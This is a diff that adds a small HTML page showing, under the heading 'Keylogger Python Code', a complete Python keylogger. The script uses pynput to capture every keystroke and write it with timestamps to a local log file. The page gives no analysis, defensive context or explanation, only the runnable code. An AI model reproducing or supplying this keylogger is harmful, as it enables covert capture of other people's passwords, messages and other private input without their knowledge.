@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Python Code Display</title>
+</head>
+<body>
+
+<h2>Keylogger Python Code</h2>
+
+<pre><code>
+from pynput.keyboard import Key, Listener
+import logging
+
+log_dir = ""
+
+logging.basicConfig(
+    filename=(log_dir + "key_log.txt"),
+    level=logging.DEBUG,
+    format='%(asctime)s: %(message)s'
+)
+
+def on_press(key):
+    logging.info(str(key))
+
+with Listener(on_press=on_press) as listener:
+    listener.join()
+</code></pre>
+
+</body>
+</html>
